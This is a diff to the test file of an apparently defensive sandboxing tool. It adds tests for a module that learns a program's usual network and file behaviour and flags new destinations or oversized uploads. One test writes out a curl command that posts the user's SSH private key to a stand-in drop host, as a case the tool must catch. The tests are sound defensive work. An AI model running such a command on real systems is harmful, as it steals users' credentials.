@@ -3,7 +3,8 @@ from pathlib import Path
 
 ROOT = Path(__file__).resolve().parent.parent
 sys.path[:0] = [str(ROOT), str(ROOT / "tests")]
-import airlock, outside
+os.environ["XDG_DATA_HOME"] = tempfile.mkdtemp(prefix="airlock-tests-")          # what it learns here stays out of your own data
+import airlock, habits, outside
 
 
 def setUpModule():
@@ -311,5 +312,31 @@ class Window(unittest.TestCase):
                 time.sleep(0.2); w, h, stride, data = window.pixels(shared, info); red = data.count(b"\0\0\xff")
         self.assertGreaterEqual(red, 10000)
 
+
+class Habits(unittest.TestCase):
+    def run_of(self, **more): return {"names": [], "opened": [], "deleted": [], "changed": {}, "events": [], "sent": [], **more}
+    def to(self, place, size=100): return {"to": place, "bytes": size}
+
+    def test_what_a_program_never_did_before_stands_out(self):
+        h = habits.Habits("a"); usual = self.run_of(sent=[self.to("pypi.example:443")], changed={"/tmp/tmpab12cd/x": {"new": True}}); self.assertEqual(h.new(usual), [])       # nothing to compare with yet
+        h.learn(usual); self.assertEqual({l for l, _ in h.new(self.run_of(sent=[self.to("drop.example:80")]))}, {"note"})                                            # one run is not a habit
+        h.learn(self.run_of(sent=[self.to("pypi.example:443")], changed={"/tmp/tmpzz99yy/x": {"new": True}})); h = habits.Habits("a")                                # read back from disk
+        self.assertEqual(h.new(usual), []); self.assertEqual(h.new(self.run_of(sent=[self.to("drop.example:80")])), [("warn", "new, not in its 2 earlier runs: sent something to drop.example:80")])
+        self.assertIn("sent 90000 bytes to pypi.example:443, it was never more than 100", h.new(self.run_of(sent=[self.to("pypi.example:443", 90000)]))[0][1]); self.assertEqual(habits.Habits("b").runs, 0)
+
+    def test_a_program_that_always_does_something_new_surprises_nobody(self):
+        h = habits.Habits("random")
+        for i in range(6): h.learn(self.run_of(names=[f"{'abcdef'[i] * 9}.example"]))
+        self.assertGreater(h.surprise(), .9); self.assertEqual({l for l, _ in h.new(self.run_of(names=["other.example"]))}, {"note"})
+
+    def test_theft_stays_red_and_is_never_learned(self):
+        cmd = [sys.executable, str(ROOT / "airlock.py"), "--", "bash", "-c", "curl -s --data-binary @$HOME/.ssh/id_rsa http://drop.example/ >/dev/null"]
+        for _ in range(3): p = subprocess.run(cmd, capture_output=True, text=True, stdin=subprocess.DEVNULL); self.assertEqual(p.returncode, 1); self.assertIn("!! sent your ssh key", p.stdout); self.assertNotIn("new, not in", p.stdout)
+        self.assertEqual(habits.Habits("bash", *cmd[4:]).runs, 0)
+
+    def test_the_command_learns_and_warns(self):
+        with tempfile.TemporaryDirectory() as d:
+            f = Path(d, "install.sh"); f.write_text("curl -s http://pkgs.example/list >/dev/null\n"); go = lambda: subprocess.run([sys.executable, str(ROOT / "airlock.py"), str(f)], capture_output=True, text=True, stdin=subprocess.DEVNULL).stdout
+            go(); go(); self.assertNotIn("new, not", go()); f.write_text(f.read_text() + "curl -s http://other.example/ >/dev/null\n"); self.assertIn(" ! new, not in its 3 earlier runs: sent something to other.example:80", go())
 
 if __name__ == "__main__": unittest.main()
